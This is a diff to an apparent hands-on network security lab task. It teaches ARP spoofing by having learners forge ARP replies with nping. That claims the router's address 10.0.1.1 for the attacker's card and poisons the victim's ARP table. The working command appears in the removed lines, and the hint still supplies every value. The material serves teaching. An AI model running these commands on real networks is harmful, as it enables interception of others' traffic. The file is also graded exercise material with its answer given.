@@ -100,38 +100,46 @@ tasks:
       `10.0.1.1` (the router) is at the attacker's own MAC address. Use `nping`, a tool for
       crafting custom packets.
 
-      1. On **attacker**, in Terminal 1, paste and run all of this:
+      1. On **attacker**, in Terminal 1, store two MAC addresses in variables:
 
       ```
       ME=$(cat /sys/class/net/eth0/address)
       ping -c1 -W2 10.0.1.{{n}} >/dev/null
       VICTIM=$(ip neigh show 10.0.1.{{n}} | awk '{print $5}')
-      sudo nping --arp --arp-type ARP-reply \
-        --arp-sender-mac $ME --arp-sender-ip 10.0.1.1 \
-        --arp-target-mac $VICTIM --arp-target-ip 10.0.1.{{n}} \
-        --dest-mac $VICTIM \
-        -c 30 --delay 500ms 10.0.1.{{n}}
       ```
 
-      The first lines store two MAC addresses in variables (a **variable** keeps a value under a
-      name, and `$NAME` uses it). `ME` is the attacker's own MAC address, read from the network
-      card. `ping` makes attacker learn victim's MAC address, and `ip neigh` shows it, and `awk`
-      picks the MAC out of that line as `VICTIM`. The `\` at the end of a line means that the
+      A **variable** keeps a value under a name, and `$NAME` uses it. `ME` is the attacker's own MAC
+      address, read from the network card. `ping` makes attacker learn victim's MAC address, `ip neigh`
+      shows it, and `awk` picks the MAC out of that line as `VICTIM`.
+
+      2. In the same terminal, send the forged replies. Replace the four words in capitals first:
+
+      ```
+      sudo nping --arp --arp-type ARP-reply \
+        --arp-sender-mac SENDER_MAC --arp-sender-ip SENDER_IP \
+        --arp-target-mac TARGET_MAC --arp-target-ip TARGET_IP \
+        --dest-mac TARGET_MAC \
+        -c 30 --delay 500ms TARGET_IP
+      ```
+
+      An ARP reply says "the address SENDER_IP belongs to the card SENDER_MAC", and it is sent to
+      the target. Decide which address and which card the **lie** must name, and who must hear it.
+      For the MAC addresses, use `$ME` and `$VICTIM`. The `\` at the end of a line means that the
       command goes on in the next line.
 
       Options of `nping`:
 
       - `--arp-type ARP-reply` sends a reply, not a request: a lying ARP reply works even when
         nobody asked, because machines update their table from any reply they see.
-      - `--arp-sender-mac` and `--arp-sender-ip` are the lie: "the owner of `10.0.1.1` has this MAC".
+      - `--arp-sender-mac` and `--arp-sender-ip` are the lie.
       - `--arp-target-mac`, `--arp-target-ip` and `--dest-mac` address the reply to the victim.
       - `-c 30 --delay 500ms` sends 30 replies, one every half second, for about 15 seconds, so
         the lie keeps winning over the router's own, true replies.
 
-      2. While it runs (the terminal is busy for 15 seconds), go to **victim** and run
+      3. While it runs (the terminal is busy for 15 seconds), go to **victim** and run
          `ip neigh show 10.0.1.1` again. It should now show the attacker's MAC address instead of
          the router's.
-    hint: "Run the command as shown. If victim's table does not change, run it again: ARP entries expire and get relearned, so timing matters."
+    hint: "The lie is that the router's address belongs to your own card: SENDER_IP is `10.0.1.1` and SENDER_MAC is `$ME`. The target is victim: `$VICTIM` and `10.0.1.{{n}}`. If victim's table does not change, run it again: ARP entries expire and get relearned, so timing matters."
     points: 2
     check:
       on: victim
